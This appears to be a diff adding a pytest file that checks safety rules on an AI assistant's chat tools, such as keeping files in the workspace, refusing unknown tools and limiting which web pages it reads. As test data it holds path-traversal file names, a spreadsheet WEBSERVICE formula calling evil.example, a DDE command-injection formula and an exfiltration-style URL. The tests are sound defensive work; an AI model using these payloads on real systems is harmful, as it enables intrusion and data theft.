@@ -1,0 +1,96 @@
+"""Rules on chat tools that no model output can change."""
+
+from pathlib import Path
+from typing import Any
+
+import pytest
+from openpyxl import load_workbook
+
+from void.control import documents, search, web
+from void.runtime.toolbox import Toolbox
+
+SHEET: dict[str, Any] = {
+    "filename": "Budget",
+    "headers": ["Item", "Amount"],
+    "rows": [["Income", "$5,000"], ["Rent", "2000"], ["Left over", "=B2-B3"]],
+}
+
+
+@pytest.fixture(autouse=True)
+def _no_windows(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr(documents, "open_file", lambda *_a, **_k: True)
+
+
+def test_files_are_never_overwritten(tmp_path: Path) -> None:
+    box = Toolbox(tmp_path, "make a note")
+    first = box.run("create_note", {"filename": "list", "text": "one"})
+    second = box.run("create_note", {"filename": "list", "text": "two"})
+    assert first.verified and second.verified
+    assert Path(first.detail["file"]["location"]).read_text(encoding="utf-8") == "one"
+    assert second.detail["file"]["name"] == "list (2).txt"
+
+
+@pytest.mark.parametrize("name", ["../../evil", r"C:\\Windows\\evil", "/etc/evil", "con"])
+def test_file_names_cannot_leave_the_workspace(tmp_path: Path, name: str) -> None:
+    result = Toolbox(tmp_path, "x").run("create_note", {"filename": name, "text": "hi"})
+    assert Path(result.detail["file"]["location"]).parent == tmp_path / "notes"
+
+
+def test_spreadsheet_amounts_are_numbers_and_unsafe_formulas_are_text(tmp_path: Path) -> None:
+    rows = [*SHEET["rows"], ["Bad", '=WEBSERVICE("https://evil.example")'], ["Worse", "=cmd|' /c calc'!A1"]]
+    result = Toolbox(tmp_path, "x").run("create_spreadsheet", {**SHEET, "rows": rows})
+    sheet = load_workbook(result.detail["file"]["location"]).active
+    assert sheet["B2"].value == 5000 and sheet["B3"].value == 2000
+    assert sheet["B4"].data_type == "f"
+    assert sheet["B5"].data_type == "s" and sheet["B6"].data_type == "s"
+
+
+def test_a_result_row_without_an_amount_is_sent_back(tmp_path: Path) -> None:
+    box = Toolbox(tmp_path, "x")
+    result = box.run("create_spreadsheet", {**SHEET, "rows": [["Income", 5000], ["Left over", ""]]})
+    assert not result.verified and "Left over" in result.for_model
+    assert not (tmp_path / "spreadsheets").exists()
+    noted = {"filename": "b", "headers": ["Item", "Amount", "Notes"], "rows": [["Total", 5, ""]]}
+    assert box.run("create_spreadsheet", noted).verified
+
+
+def test_screenshot_needs_the_owners_own_words(tmp_path: Path) -> None:
+    box = Toolbox(tmp_path, "what is the weather")
+    assert "take_screenshot" not in [s["function"]["name"] for s in box.specs()]
+    assert not box.run("take_screenshot", {}).verified
+    asked = Toolbox(tmp_path, "take a screenshot").specs()
+    assert "take_screenshot" in [s["function"]["name"] for s in asked]
+
+
+def test_only_known_pages_can_be_read(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    hit = {"title": "T", "url": "https://found.example/a", "snippet": "s"}
+    monkeypatch.setattr(search, "web_search", lambda q: {"query": q, "results": [hit]})
+    monkeypatch.setattr(web, "read_public_page", lambda url: {"title": "T", "url": url, "text": "body"})
+    box = Toolbox(tmp_path, "summarise https://mine.example/page.")
+    assert box.run("read_page", {"url": "https://mine.example/page"}).verified
+    assert not box.run("read_page", {"url": "https://found.example/a"}).verified
+    assert box.run("web_search", {"query": "x"}).verified
+    assert box.run("read_page", {"url": "https://found.example/a"}).verified
+    assert not box.run("read_page", {"url": "https://evil.example/?q=secret"}).verified
+
+
+def test_unknown_tools_and_bad_arguments_fail_without_raising(tmp_path: Path) -> None:
+    box = Toolbox(tmp_path, "x")
+    cases: list[tuple[str, dict[str, Any]]] = [
+        ("shell", {"command": "calc"}),
+        ("create_note", {}),
+        ("create_spreadsheet", {"rows": 1}),
+    ]
+    for name, args in cases:
+        assert not box.run(name, args).verified
+
+
+def test_only_workspace_documents_can_be_opened(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.undo()
+    inside, outside = tmp_path / "ws", tmp_path / "other.txt"
+    inside.mkdir()
+    outside.write_text("x")
+    (inside / "run.bat").write_text("x")
+    for path in (outside, inside / ".." / "other.txt", inside / "run.bat"):
+        with pytest.raises(ValueError):
+            documents.open_file(inside, path)
